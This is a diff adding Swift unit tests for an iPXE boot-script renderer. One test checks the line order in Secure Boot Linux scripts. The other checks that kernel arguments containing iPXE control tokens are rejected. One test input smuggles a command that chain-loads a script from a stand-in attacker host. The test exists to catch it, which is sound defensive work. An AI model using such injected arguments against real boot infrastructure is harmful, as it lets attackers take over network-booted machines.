@@ -64,6 +64,66 @@ struct IPXERendererTests {
         }
     }
 
+    @Test("Secure Boot Linux installs the distribution shim after loading exact payloads")
+    func secureBootLinuxScript() throws {
+        let entry = try IPXEBootEntry(
+            id: "ubuntu-secure",
+            title: "Ubuntu 24.04.4 Secure Boot",
+            payload: .secureBootLinux(
+                kernel: try ManagedRelativePath("assets/ubuntu/casper/vmlinuz"),
+                initrds: [try ManagedRelativePath("assets/ubuntu/casper/initrd")],
+                shim: try ManagedRelativePath("assets/ubuntu/EFI/boot/bootx64.efi"),
+                arguments: ["ip=dhcp", "boot=casper"]
+            )
+        )
+
+        let script = try IPXEScriptRenderer.renderBootScript(endpoint: endpoint, entry: entry)
+        let kernel = try #require(script.range(of: "kernel http://192.168.50.10:8080/assets/ubuntu/casper/vmlinuz"))
+        let initrd = try #require(script.range(of: "initrd --name initrd http://192.168.50.10:8080/assets/ubuntu/casper/initrd"))
+        let shim = try #require(script.range(of: "shim http://192.168.50.10:8080/assets/ubuntu/EFI/boot/bootx64.efi"))
+        let boot = try #require(script.range(of: "boot || goto failed"))
+        #expect(kernel.lowerBound < initrd.lowerBound)
+        #expect(initrd.lowerBound < shim.lowerBound)
+        #expect(shim.lowerBound < boot.lowerBound)
+    }
+
+    @Test("Linux arguments reject iPXE control-flow tokens")
+    func linuxArgumentInjection() throws {
+        for argument in [
+            "x ; chain http://attacker.invalid/evil.ipxe ; y",
+            ";",
+            "&&",
+            "||",
+            "#comment",
+            "console=ttyS0\tchain",
+            "console=écran",
+        ] {
+            let payloads: [IPXEBootPayload] = [
+                .linux(
+                    kernel: try ManagedRelativePath("assets/ubuntu/casper/vmlinuz"),
+                    initrds: [try ManagedRelativePath("assets/ubuntu/casper/initrd")],
+                    arguments: [argument]
+                ),
+                .secureBootLinux(
+                    kernel: try ManagedRelativePath("assets/ubuntu/casper/vmlinuz"),
+                    initrds: [try ManagedRelativePath("assets/ubuntu/casper/initrd")],
+                    shim: try ManagedRelativePath("assets/ubuntu/EFI/boot/bootx64.efi"),
+                    arguments: [argument]
+                ),
+            ]
+            for payload in payloads {
+                let entry = try IPXEBootEntry(
+                    id: "unsafe-argument",
+                    title: "Unsafe argument",
+                    payload: payload
+                )
+                #expect(throws: IPXERenderError.self) {
+                    try IPXEScriptRenderer.renderBootScript(endpoint: endpoint, entry: entry)
+                }
+            }
+        }
+    }
+
     @Test("Display text is quoted and line-based script injection is rejected")
     func escaping() throws {
         let entry = try IPXEMenuEntry(
